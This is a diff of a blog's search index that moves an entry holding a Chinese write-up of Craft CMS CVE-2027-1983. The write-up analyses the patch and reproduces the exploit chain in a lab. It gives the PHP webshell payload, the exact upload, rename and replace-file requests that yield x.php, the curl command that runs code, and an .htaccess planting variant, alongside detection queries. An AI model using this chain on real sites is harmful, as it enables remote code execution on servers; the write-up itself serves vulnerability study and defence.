@@ -1143,6 +1143,93 @@
       </tags>
   </entry>
   <entry>
+    <title>为什么 Craft CMS 5.12.4 的 filename 参数能把上传的 json 写成 x.php 执行（CVE-2027-1983）</title>
+    <url>/2027/01/02/craft-cms-5124-filename-replace-file-xphp-rce/</url>
+    <content><![CDATA[<h2 id="5125-改了两处"><a class="anchor" href="#5125-改了两处">#</a> 5.12.5 改了两处</h2>
+<p>12 月 30 日，Craft CMS 发布 GHSA-9p3q-pccj-957r（CVE-2027-1983）。公告写得很克制： <code>/actions/elements/save</code>  和行内编辑能通过请求参数改资产的  <code>filename</code> ，这条路绕过  <code>newFilename</code>  要走的扩展名校验，磁盘上的文件仍留在原位； <code>/actions/assets/replace-file</code>  在同时传  <code>assetId</code>  和  <code>sourceAssetId</code>  时，会把源资产的文件内容拷到目标资产当前的文件名下，名字没有变，扩展名也就没人查。两件事接在一起，一个有资产权限的账号就能把装着服务端代码的文件写成  <code>x.php</code> 。</p>
+<a id="more"></a>
+<p>修复只有一个 commit，614c797a。第一处在  <code>src/elements/Asset.php</code> （1398 行）新增了一个重写：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">setAttributesFromRequest</span>(<span class="params"><span class="keyword">array</span> $values</span>): <span class="title">void</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="comment">// The filename can only be changed via `newFilename` or `newLocation`, which validate it and move the file</span></span><br><span class="line">    <span class="keyword">unset</span>($values[<span class="string">&#x27;filename&#x27;</span>]);</span><br><span class="line"></span><br><span class="line">    <span class="built_in">parent</span>::setAttributesFromRequest($values);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>第二处在  <code>src/services/Assets.php</code>  的  <code>replaceAssetFile()</code>  开头（183 到 190 行）：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// The filename may be the asset&#x27;s current one, which won&#x27;t get validated when saving</span></span><br><span class="line">$extension = strtolower(pathinfo($filename, PATHINFO_EXTENSION));</span><br><span class="line"><span class="keyword">if</span> (!in_array($extension, Craft::$app-&gt;getConfig()-&gt;getGeneral()-&gt;allowedFileExtensions, <span class="literal">true</span>)) &#123;</span><br><span class="line">    <span class="keyword">throw</span> <span class="keyword">new</span> AssetDisallowedExtensionException(Craft::t(<span class="string">&#x27;app&#x27;</span>, <span class="string">&#x27;“&#123;extension&#125;” is not an allowed file extension.&#x27;</span>, [</span><br><span class="line">        <span class="string">&#x27;extension&#x27;</span> =&gt; $extension,</span><br><span class="line">    ]));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>同一个 commit 还把  <code>Asset::canSave()</code>  拆出  <code>canSaveInVolume()</code>  和  <code>canSaveInFolder()</code> ，换卷、换目录时也要求相应的  <code>saveAssets</code>  权限。那是权限侧的加固，跟文件名无关，这条链用不上。</p>
+<p><img data-src="/uploads/2027/01/1798845285736-0qxog-fig4_patch.png?v=1" alt="图4 5.12.5 两处改动的位置" /></p>
+<h2 id="一个-5124-的靶场"><a class="anchor" href="#一个-5124-的靶场">#</a> 一个 5.12.4 的靶场</h2>
+<p>环境是 Debian 13，PHP 8.4（nginx + php-fpm），MariaDB 11.8。项目用  <code>composer create-project craftcms/craft</code>  装下来，锁到 5.12.4 后跑  <code>php craft install/craft</code> ；edition 设成 Pro（Solo 只允许一个用户）。新建一个本地卷 uploads，文件系统目录放在 web root 下，URL 走  <code>/uploads</code> 。</p>
+<p>低权账号给的是  <code>accessCp</code>  加 uploads 卷的  <code>viewAssets</code> 、 <code>saveAssets</code> 、 <code>replaceFiles</code> 。按公告，资产是别人上传的话还要 peer 版本的那几个权限；这次两个资产都是这个账号传的。全局  <code>allowedFileExtensions</code>  保持默认，100 个后缀，里面有  <code>json</code> 、 <code>csv</code> 、 <code>js</code> 、 <code>md</code> 、 <code>txt</code> ，没有  <code>php</code> 。</p>
+<p>公告点名的入口有  <code>elements/save</code>  和  <code>element-indexes/save-elements</code>  两个，实测走的是前者；后者在行内改完一批元素之后也是走  <code>setAttributesFromRequest()</code>  落库，同一段代码同一个洞。</p>
+<p>顺便记一下卷的配置。Craft 5 把卷和文件系统的定义放在 project config 里（ <code>volumes</code>  表和  <code>fs</code>  的 YAML 配置），本地卷的  <code>path</code>  指向  <code>web/uploads</code> ， <code>hasUrls</code>  设 true，URL 就挂到  <code>/uploads</code> 。这个目录里的 .php 会被 php-fpm 接走，整条链的落点靠的就是它。</p>
+<h2 id="第一步上传一个装着-php-的-json"><a class="anchor" href="#第一步上传一个装着-php-的-json">#</a> 第一步，上传一个装着 PHP 的 json</h2>
+<p>一开始想用图片：4x4 的 png 77 字节，尾部拼一段  <code>&lt;?php echo &quot;PWN:&quot;; system($_GET['c']); ?&gt;</code> ，一共 135 字节。上传接口  <code>/admin/actions/assets/upload</code>  返回 200，磁盘上却只剩 100 字节，尾部的 PHP 段不见了。</p>
+<p>问题在  <code>src/elements/Asset.php</code>  第 3440 行。CP 上传的图片在保存前要过一遍  <code>Image::cleanImageByPath()</code> ， <code>sanitizeCpImageUploads</code>  默认是开的，重新编码会顺带丢掉文件尾部的追加数据。</p>
+<p>把载体换成  <code>phpsrc.json</code> ，58 字节的纯 PHP，同样走  <code>/admin/actions/assets/upload</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/assets/upload   folderId=1   assets-upload=phpsrc.json</span><br><span class="line">200  &#123;&quot;filename&quot;:&quot;phpsrc.json&quot;,&quot;assetId&quot;:10,&quot;url&quot;:&quot;http://127.0.0.1:8080/uploads/phpsrc.json&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>再传一张正常的  <code>shot.png</code>  当目标（assetId 11）。现在手上有一份带代码的允许扩展名文件，和一个随便什么资产。</p>
+<p><img data-src="/uploads/2027/01/1798844640626-q3cpx-fig1_chain.png?v=1" alt="图1 三步链" /></p>
+<h2 id="第二步用-filename-参数改掉数据库里的名字"><a class="anchor" href="#第二步用-filename-参数改掉数据库里的名字">#</a> 第二步，用 filename 参数改掉数据库里的名字</h2>
+<p>请求  <code>elements/save</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/elements/save</span><br><span class="line">elementType=craft\elements\Asset</span><br><span class="line">elementId=11</span><br><span class="line">filename=x.php</span><br></pre></td></tr></table></figure>
+<p>5.12.4 返回 200。响应里的  <code>element.filename</code>  已经是  <code>x.php</code> ， <code>kind</code>  跟着变成  <code>php</code> ， <code>locationError</code>  是 null。回头看磁盘， <code>shot.png</code>  还在原处，只是 11 号资产在数据库里叫  <code>x.php</code> 。</p>
+<p>同样两个资产，把参数换成  <code>newFilename=z.php</code> ，结果完全不同：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">HTTP 400  locationError=&quot;disallowed_extension&quot;</span><br><span class="line">newLocation=&quot;&#123;folder:1&#125;z.php&quot;  filename=ctrl2.png</span><br></pre></td></tr></table></figure>
+<p><code>newFilename</code>  会在  <code>Asset::beforeSave()</code>  里先拼出  <code>newLocation</code> ，再交给  <code>AssetLocationValidator</code> ；校验器拿新名字的扩展名跟  <code>allowedFileExtensions</code>  比对， <code>php</code>  不在名单里，返回  <code>disallowed_extension</code> 。</p>
+<p><code>filename</code>  走的是另一条路。 <code>setAttributesFromRequest()</code>  把请求参数交给  <code>setAttributes()</code> ， <code>Asset::setFilename('x.php')</code>  写进  <code>_filename</code> 。等  <code>beforeSave()</code>  执行到这段：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;_filename)) &#123;</span><br><span class="line">    <span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;newLocation)) &#123;</span><br><span class="line">        [, <span class="keyword">$this</span>-&gt;filename] = Assets::parseFileLocation(<span class="keyword">$this</span>-&gt;newLocation);</span><br><span class="line">    &#125; <span class="keyword">elseif</span> (<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;newFilename)) &#123;</span><br><span class="line">        <span class="keyword">$this</span>-&gt;filename = <span class="keyword">$this</span>-&gt;newFilename;</span><br><span class="line">        <span class="keyword">$this</span>-&gt;newFilename = <span class="literal">null</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>_filename</code>  已经有值， <code>newFilename</code>  /  <code>newLocation</code>  整段被跳过， <code>newLocation</code>  一直是空的，校验器没有入口。于是名字改了，文件没搬，扩展名也没查。</p>
+<p><img data-src="/uploads/2027/01/1798845278441-j0rbg-fig2_two_paths.png?v=1" alt="图2 newFilename 与 filename 的差别" /></p>
+<h2 id="第三步replace-file-把内容写进-xphp"><a class="anchor" href="#第三步replace-file-把内容写进-xphp">#</a> 第三步，replace-file 把内容写进 x.php</h2>
+<p>接下来是  <code>assets/replace-file</code> ，参数只有两个 id：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/assets/replace-file</span><br><span class="line">assetId=11        (目标，数据库里的名字是 x.php)</span><br><span class="line">sourceAssetId=10  (内容源 phpsrc.json)</span><br></pre></td></tr></table></figure>
+<p>返回 200：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">&#123;&quot;assetId&quot;:&quot;11&quot;,&quot;filename&quot;:&quot;x.php&quot;,&quot;formattedSize&quot;:&quot;58 B&quot;,&quot;formattedSizeInBytes&quot;:&quot;58 bytes&quot;,&quot;resultingUrl&quot;:&quot;http://127.0.0.1:8080/uploads/x.php&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>5.12.4 的  <code>actionReplaceFile()</code>  在拿到  <code>assetId + sourceAssetId</code>  时会调  <code>$assets-&gt;replaceAssetFile($assetToReplace, $tempPath, $assetToReplace-&gt;getFilename(), ...)</code> 。第三个参数就是目标资产当前的名字  <code>x.php</code> ； <code>replaceAssetFile()</code>  收到名字后没有任何扩展名检查，设好  <code>tempFilePath</code> 、 <code>newFilename</code>  就  <code>saveElement()</code> ，文件写到了  <code>uploads/x.php</code> ，内容就是那 58 字节。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl <span class="string">&#x27;http://127.0.0.1:8080/uploads/x.php?c=id&#x27;</span></span><br><span class="line">PWN:uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure>
+<p>php-fpm 跑这段代码，用户就是 web 服务器用户。从上传到执行，三个请求，账号权限只到  <code>viewAssets</code>  /  <code>saveAssets</code>  /  <code>replaceFiles</code> 。</p>
+<h2 id="5125-上重放同一套请求"><a class="anchor" href="#5125-上重放同一套请求">#</a> 5.12.5 上重放同一套请求</h2>
+<p>另起一套 5.12.5 的 install（8081 端口），账号、卷、权限照旧：</p>
+<ul>
+<li><code>filename=x.php</code>  返回 200，但  <code>element.filename</code>  还是  <code>shot2.png</code> ， <code>kind</code>  是  <code>image</code> ，参数被  <code>unset</code>  掉了。</li>
+<li>升级前就已经叫  <code>x.php</code>  的存量资产（这里直接改库模拟），再拿来做  <code>replace-file</code> ，5.12.5 在  <code>Assets.php</code>  第 186 行抛异常： <code>500  &#123;&quot;name&quot;:&quot;Disallowed asset extension&quot;,&quot;message&quot;:&quot;“php” is not an allowed file extension.&quot;,&quot;exception&quot;:&quot;craft\\errors\\AssetDisallowedExtensionException&quot;&#125;</code> 。</li>
+</ul>
+<p>这条扩展名检查用的是  <code>strtolower(pathinfo($filename, PATHINFO_EXTENSION))</code> ，取的是末尾那个点后面的部分： <code>Test.PDF</code>  会被归一成  <code>pdf</code>  放过， <code>Test.txt.php</code>  取到  <code>php</code>  被拒； <code>allowedFileExtensions</code>  读的是全局 general 配置，不是卷上一份单独的名单。公告的修法里还有一条给站长的临时建议：没法立刻升级的，先把不受信任账号的 “替换文件” 权限收掉。</p>
+<p><img data-src="/uploads/2027/01/1798845282199-0au6d-fig3_compare.png?v=1" alt="图3 5.12.4 与 5.12.5 的响应对比" /></p>
+<p>6.0.0-beta.3 的对应代码是同一套： <code>src/Asset/Elements/Asset.php:2969</code>  的  <code>unset($values['filename'])</code> 、 <code>src/Asset/Assets.php:138-144</code>  的扩展名检查、 <code>src/Asset/Policies/AssetPolicy.php:42</code>  的  <code>canSave</code> 。逐文件对过，没有多出针对这条链的额外拦截。</p>
+<h2 id="边上两点"><a class="anchor" href="#边上两点">#</a> 边上两点</h2>
+<p>公告里提了适用范围：卷的文件系统要在 web 服务器执行 PHP 的路径下（本地卷在 web root 里，并且 web server 会执行 .php），远程存储的卷最多只是存下了一个不该存的后缀，执行不了。</p>
+<p>要排查存量，先把  <code>assets</code>  表里  <code>filename</code>  的扩展名跟  <code>allowedFileExtensions</code>  对一遍：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">select</span> <span class="keyword">id</span>, filename <span class="keyword">from</span> assets</span><br><span class="line"><span class="keyword">where</span> <span class="keyword">lower</span>(substring_index(filename, <span class="string">&#x27;.&#x27;</span>, <span class="number">-1</span>)) <span class="keyword">not</span> <span class="keyword">in</span> (<span class="string">&#x27;jpg&#x27;</span>,<span class="string">&#x27;jpeg&#x27;</span>,<span class="string">&#x27;png&#x27;</span>,<span class="string">&#x27;gif&#x27;</span>,<span class="string">&#x27;json&#x27;</span>,<span class="string">&#x27;zip&#x27;</span>);</span><br></pre></td></tr></table></figure>
+<p>这条查询能捞到表里还挂着异常后缀的记录，但它只看了数据库。下一节会让它漏掉一类更隐蔽的残留。</p>
+<p>从攻击面看，这条链的门槛就在三个资产权限，加上一个本地卷。上传接口本来就会把文件写进卷里，这是正常功能；会出问题的是 “给资产重新起名” 和 “拿另一个资产的内容覆盖它” 这两件日常操作叠在一起，中间的扩展名校验被  <code>filename</code>  这条赋值路径绕了过去。</p>
+<p>5.12.5 里  <code>setAttributesFromRequest()</code>  的注释写得很清楚：文件名只能通过  <code>newFilename</code>  或  <code>newLocation</code>  改，因为那两条路会校验并搬文件。这句话把原来缺的那块说破了： <code>filename</code>  一直是个可以被请求直接赋值、又没人校验的属性。</p>
+<h2 id="改回原名之后"><a class="anchor" href="#改回原名之后">#</a> 改回原名之后</h2>
+<p><code>filename</code>  这个参数不是一次性的。资产被改成  <code>shell_w.php</code> 、 <code>replace-file</code>  把内容写进去之后，对同一个资产再发一次  <code>elements/save</code> ，把  <code>filename</code>  填回原来的  <code>note_w.txt</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /index.php?p=actions/elements/save</span><br><span class="line">elementType=craft\elements\Asset&amp;elementId=10&amp;filename=note_w.txt</span><br><span class="line"></span><br><span class="line">200  element.filename=note_w.txt  element.kind=text</span><br><span class="line">assets: 10 | note_w.txt | text</span><br></pre></td></tr></table></figure>
+<p>磁盘没有变化。 <code>filename</code>  只改数据库那一列，不走  <code>newLocation</code> ，也不搬文件，第一次改名留下的状态还在： <code>uploads/</code>  里同时躺着  <code>note_w.txt</code>  和  <code>shell_w.php</code> ，后者在  <code>assets</code>  表里已经找不到对应记录。再请求一次  <code>http://127.0.0.1:8899/uploads/shell_w.php</code> ，输出不变，还是  <code>RCE-OK 42 Linux</code> 。</p>
+<p><img data-src="/uploads/2027/01/1798850305348-rj6q0-cms7_fig5_revert_blindspot.png?v=2" alt="图5 改回原名前后的表与磁盘" /></p>
+<p>改回去之后，上一节那条按  <code>assets.filename</code>  查扩展名的 SQL 就扫不到东西了：表里是干净的  <code>note_w.txt</code> ，可执行的  <code>shell_w.php</code>  只存在于文件系统里。想覆盖这种状态，得把卷目录的文件清单和  <code>assets</code>  表做差集：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">find web/uploads -<span class="built_in">type</span> f -<span class="built_in">printf</span> <span class="string">&#x27;%f\n&#x27;</span> | sort &gt; disk.txt</span><br><span class="line">mysql -N -B -e <span class="string">&quot;select filename from assets where dateDeleted is null&quot;</span> &gt; db.txt</span><br><span class="line">comm -23 disk.txt db.txt     <span class="comment"># 磁盘上有、表里没有的文件</span></span><br></pre></td></tr></table></figure>
+<p>同一元素在应用日志里还会留下两次  <code>elements/save</code> （一次改成 php、一次改回 txt），结合访问日志里对  <code>shell_w.php</code>  的 200，是另一条可查的线。只扫表和只看日志都不够，两边对一次最稳。</p>
+<h2 id="另外两个落点"><a class="anchor" href="#另外两个落点">#</a> 另外两个落点</h2>
+<p><code>.htaccess</code> 。扩展名校验挂在  <code>newLocation</code>  上，前提是名字变了； <code>filename</code>  不走这条路，填什么名字都行。把  <code>filename</code>  设成  <code>.htaccess</code> ， <code>pathinfo()</code>  给出的扩展名是  <code>htaccess</code> ，5.12.4 照收不误；再  <code>replace-file</code>  一次，卷目录里就多了一个 56 字节的  <code>.htaccess</code> ，内容就是上传文件的原文：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST elements/save        elementId=7&amp;filename=.htaccess   200</span><br><span class="line">POST assets/replace-file  assetId=7&amp;sourceAssetId=6        200</span><br><span class="line">web/uploads/.htaccess     56 B   SetHandler application/x-httpd-php</span><br></pre></td></tr></table></figure>
+<p>Apache 的卷目录开了  <code>AllowOverride</code>  时，这个文件能把 PHP 处理器重新挂回  <code>uploads/</code> ，对「上传目录禁止执行 PHP」的加固是条绕路。本文靶场只跑 PHP 内置服务器，落盘这一步是实测到的，Apache 下的执行没有在这里复测。5.12.5 上同一个存量资产会 500： <code>“htaccess” is not an allowed file extension.</code> 。</p>
+<p>路径分隔符走不通。 <code>filename=../trip7.php</code>  在 5.12.4 上同样保存成功， <code>assets</code>  表里存的就是  <code>../trip7.php</code> ， <code>kind</code>  变成  <code>php</code> ；可到  <code>replace-file</code>  落盘时，Local 文件系统在  <code>prefixPath()</code>  里把  <code>..</code>  拒了：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST assets/replace-file → HTTP 500</span><br><span class="line">&#123;&quot;name&quot;:&quot;Filesystem Error&quot;,&quot;message&quot;:&quot;The path `..` is not contained.&quot;,&quot;exception&quot;:&quot;craft\\errors\\FsException&quot;&#125;</span><br><span class="line">src/fs/Local.php:430</span><br></pre></td></tr></table></figure>
+<p>所以这条链写不出  <code>uploads/</code>  之外的文件。同族的改名入口也在 5.12.4 上过了一遍： <code>assets/move-asset</code>  带  <code>filename=renamed.php</code>  返回 200，响应体里是  <code>&quot;conflict&quot;:&quot;“php” is not an allowed file extension.&quot;</code> ，库里没动； <code>elements/save</code>  直接发  <code>newFilename=zzz.php</code>  是 400  <code>locationError=disallowed_extension</code> 。校验器本身是好的，空档只在  <code>filename</code>  这条不经过  <code>newLocation</code>  的赋值路径上。</p>
+<p><img data-src="/uploads/2027/01/1798851229078-xt2st-cms7_fig6_variants_v2.png?v=2" alt="图6 .htaccess 落盘与 ../ 被拒" /></p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>RCE</tag>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2027-1983</tag>
+        <tag>Craft CMS</tag>
+        <tag>文件上传</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>一条伪造的 ICMPv4 把 IPv6 套接字里的占位地址换成了 IPv4 路由</title>
     <url>/2026/12/31/confusedtcp-cve-2026-157840-ipv6-placeholder-127-0-0-6-forged-icmpv4-rtable/</url>
     <content><![CDATA[<h2 id="一个-accept-出来的-ipv6-套接字里蹲着-127006"><a class="anchor" href="#一个-accept-出来的-ipv6-套接字里蹲着-127006">#</a> 一个 accept 出来的 IPv6 套接字里，蹲着 127.0.0.6</h2>
@@ -1264,93 +1351,6 @@
         <tag>CVE-2026-157840</tag>
         <tag>TCP/IP</tag>
         <tag>IPv6</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>为什么 Craft CMS 5.12.4 的 filename 参数能把上传的 json 写成 x.php 执行（CVE-2027-1983）</title>
-    <url>/2027/01/02/craft-cms-5124-filename-replace-file-xphp-rce/</url>
-    <content><![CDATA[<h2 id="5125-改了两处"><a class="anchor" href="#5125-改了两处">#</a> 5.12.5 改了两处</h2>
-<p>12 月 30 日，Craft CMS 发布 GHSA-9p3q-pccj-957r（CVE-2027-1983）。公告写得很克制： <code>/actions/elements/save</code>  和行内编辑能通过请求参数改资产的  <code>filename</code> ，这条路绕过  <code>newFilename</code>  要走的扩展名校验，磁盘上的文件仍留在原位； <code>/actions/assets/replace-file</code>  在同时传  <code>assetId</code>  和  <code>sourceAssetId</code>  时，会把源资产的文件内容拷到目标资产当前的文件名下，名字没有变，扩展名也就没人查。两件事接在一起，一个有资产权限的账号就能把装着服务端代码的文件写成  <code>x.php</code> 。</p>
-<a id="more"></a>
-<p>修复只有一个 commit，614c797a。第一处在  <code>src/elements/Asset.php</code> （1398 行）新增了一个重写：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">public</span> <span class="function"><span class="keyword">function</span> <span class="title">setAttributesFromRequest</span>(<span class="params"><span class="keyword">array</span> $values</span>): <span class="title">void</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">    <span class="comment">// The filename can only be changed via `newFilename` or `newLocation`, which validate it and move the file</span></span><br><span class="line">    <span class="keyword">unset</span>($values[<span class="string">&#x27;filename&#x27;</span>]);</span><br><span class="line"></span><br><span class="line">    <span class="built_in">parent</span>::setAttributesFromRequest($values);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第二处在  <code>src/services/Assets.php</code>  的  <code>replaceAssetFile()</code>  开头（183 到 190 行）：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// The filename may be the asset&#x27;s current one, which won&#x27;t get validated when saving</span></span><br><span class="line">$extension = strtolower(pathinfo($filename, PATHINFO_EXTENSION));</span><br><span class="line"><span class="keyword">if</span> (!in_array($extension, Craft::$app-&gt;getConfig()-&gt;getGeneral()-&gt;allowedFileExtensions, <span class="literal">true</span>)) &#123;</span><br><span class="line">    <span class="keyword">throw</span> <span class="keyword">new</span> AssetDisallowedExtensionException(Craft::t(<span class="string">&#x27;app&#x27;</span>, <span class="string">&#x27;“&#123;extension&#125;” is not an allowed file extension.&#x27;</span>, [</span><br><span class="line">        <span class="string">&#x27;extension&#x27;</span> =&gt; $extension,</span><br><span class="line">    ]));</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>同一个 commit 还把  <code>Asset::canSave()</code>  拆出  <code>canSaveInVolume()</code>  和  <code>canSaveInFolder()</code> ，换卷、换目录时也要求相应的  <code>saveAssets</code>  权限。那是权限侧的加固，跟文件名无关，这条链用不上。</p>
-<p><img data-src="/uploads/2027/01/1798845285736-0qxog-fig4_patch.png?v=1" alt="图4 5.12.5 两处改动的位置" /></p>
-<h2 id="一个-5124-的靶场"><a class="anchor" href="#一个-5124-的靶场">#</a> 一个 5.12.4 的靶场</h2>
-<p>环境是 Debian 13，PHP 8.4（nginx + php-fpm），MariaDB 11.8。项目用  <code>composer create-project craftcms/craft</code>  装下来，锁到 5.12.4 后跑  <code>php craft install/craft</code> ；edition 设成 Pro（Solo 只允许一个用户）。新建一个本地卷 uploads，文件系统目录放在 web root 下，URL 走  <code>/uploads</code> 。</p>
-<p>低权账号给的是  <code>accessCp</code>  加 uploads 卷的  <code>viewAssets</code> 、 <code>saveAssets</code> 、 <code>replaceFiles</code> 。按公告，资产是别人上传的话还要 peer 版本的那几个权限；这次两个资产都是这个账号传的。全局  <code>allowedFileExtensions</code>  保持默认，100 个后缀，里面有  <code>json</code> 、 <code>csv</code> 、 <code>js</code> 、 <code>md</code> 、 <code>txt</code> ，没有  <code>php</code> 。</p>
-<p>公告点名的入口有  <code>elements/save</code>  和  <code>element-indexes/save-elements</code>  两个，实测走的是前者；后者在行内改完一批元素之后也是走  <code>setAttributesFromRequest()</code>  落库，同一段代码同一个洞。</p>
-<p>顺便记一下卷的配置。Craft 5 把卷和文件系统的定义放在 project config 里（ <code>volumes</code>  表和  <code>fs</code>  的 YAML 配置），本地卷的  <code>path</code>  指向  <code>web/uploads</code> ， <code>hasUrls</code>  设 true，URL 就挂到  <code>/uploads</code> 。这个目录里的 .php 会被 php-fpm 接走，整条链的落点靠的就是它。</p>
-<h2 id="第一步上传一个装着-php-的-json"><a class="anchor" href="#第一步上传一个装着-php-的-json">#</a> 第一步，上传一个装着 PHP 的 json</h2>
-<p>一开始想用图片：4x4 的 png 77 字节，尾部拼一段  <code>&lt;?php echo &quot;PWN:&quot;; system($_GET['c']); ?&gt;</code> ，一共 135 字节。上传接口  <code>/admin/actions/assets/upload</code>  返回 200，磁盘上却只剩 100 字节，尾部的 PHP 段不见了。</p>
-<p>问题在  <code>src/elements/Asset.php</code>  第 3440 行。CP 上传的图片在保存前要过一遍  <code>Image::cleanImageByPath()</code> ， <code>sanitizeCpImageUploads</code>  默认是开的，重新编码会顺带丢掉文件尾部的追加数据。</p>
-<p>把载体换成  <code>phpsrc.json</code> ，58 字节的纯 PHP，同样走  <code>/admin/actions/assets/upload</code> ：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/assets/upload   folderId=1   assets-upload=phpsrc.json</span><br><span class="line">200  &#123;&quot;filename&quot;:&quot;phpsrc.json&quot;,&quot;assetId&quot;:10,&quot;url&quot;:&quot;http://127.0.0.1:8080/uploads/phpsrc.json&quot;&#125;</span><br></pre></td></tr></table></figure>
-<p>再传一张正常的  <code>shot.png</code>  当目标（assetId 11）。现在手上有一份带代码的允许扩展名文件，和一个随便什么资产。</p>
-<p><img data-src="/uploads/2027/01/1798844640626-q3cpx-fig1_chain.png?v=1" alt="图1 三步链" /></p>
-<h2 id="第二步用-filename-参数改掉数据库里的名字"><a class="anchor" href="#第二步用-filename-参数改掉数据库里的名字">#</a> 第二步，用 filename 参数改掉数据库里的名字</h2>
-<p>请求  <code>elements/save</code> ：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/elements/save</span><br><span class="line">elementType=craft\elements\Asset</span><br><span class="line">elementId=11</span><br><span class="line">filename=x.php</span><br></pre></td></tr></table></figure>
-<p>5.12.4 返回 200。响应里的  <code>element.filename</code>  已经是  <code>x.php</code> ， <code>kind</code>  跟着变成  <code>php</code> ， <code>locationError</code>  是 null。回头看磁盘， <code>shot.png</code>  还在原处，只是 11 号资产在数据库里叫  <code>x.php</code> 。</p>
-<p>同样两个资产，把参数换成  <code>newFilename=z.php</code> ，结果完全不同：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">HTTP 400  locationError=&quot;disallowed_extension&quot;</span><br><span class="line">newLocation=&quot;&#123;folder:1&#125;z.php&quot;  filename=ctrl2.png</span><br></pre></td></tr></table></figure>
-<p><code>newFilename</code>  会在  <code>Asset::beforeSave()</code>  里先拼出  <code>newLocation</code> ，再交给  <code>AssetLocationValidator</code> ；校验器拿新名字的扩展名跟  <code>allowedFileExtensions</code>  比对， <code>php</code>  不在名单里，返回  <code>disallowed_extension</code> 。</p>
-<p><code>filename</code>  走的是另一条路。 <code>setAttributesFromRequest()</code>  把请求参数交给  <code>setAttributes()</code> ， <code>Asset::setFilename('x.php')</code>  写进  <code>_filename</code> 。等  <code>beforeSave()</code>  执行到这段：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (!<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;_filename)) &#123;</span><br><span class="line">    <span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;newLocation)) &#123;</span><br><span class="line">        [, <span class="keyword">$this</span>-&gt;filename] = Assets::parseFileLocation(<span class="keyword">$this</span>-&gt;newLocation);</span><br><span class="line">    &#125; <span class="keyword">elseif</span> (<span class="keyword">isset</span>(<span class="keyword">$this</span>-&gt;newFilename)) &#123;</span><br><span class="line">        <span class="keyword">$this</span>-&gt;filename = <span class="keyword">$this</span>-&gt;newFilename;</span><br><span class="line">        <span class="keyword">$this</span>-&gt;newFilename = <span class="literal">null</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>_filename</code>  已经有值， <code>newFilename</code>  /  <code>newLocation</code>  整段被跳过， <code>newLocation</code>  一直是空的，校验器没有入口。于是名字改了，文件没搬，扩展名也没查。</p>
-<p><img data-src="/uploads/2027/01/1798845278441-j0rbg-fig2_two_paths.png?v=1" alt="图2 newFilename 与 filename 的差别" /></p>
-<h2 id="第三步replace-file-把内容写进-xphp"><a class="anchor" href="#第三步replace-file-把内容写进-xphp">#</a> 第三步，replace-file 把内容写进 x.php</h2>
-<p>接下来是  <code>assets/replace-file</code> ，参数只有两个 id：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /admin/actions/assets/replace-file</span><br><span class="line">assetId=11        (目标，数据库里的名字是 x.php)</span><br><span class="line">sourceAssetId=10  (内容源 phpsrc.json)</span><br></pre></td></tr></table></figure>
-<p>返回 200：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">&#123;&quot;assetId&quot;:&quot;11&quot;,&quot;filename&quot;:&quot;x.php&quot;,&quot;formattedSize&quot;:&quot;58 B&quot;,&quot;formattedSizeInBytes&quot;:&quot;58 bytes&quot;,&quot;resultingUrl&quot;:&quot;http://127.0.0.1:8080/uploads/x.php&quot;&#125;</span><br></pre></td></tr></table></figure>
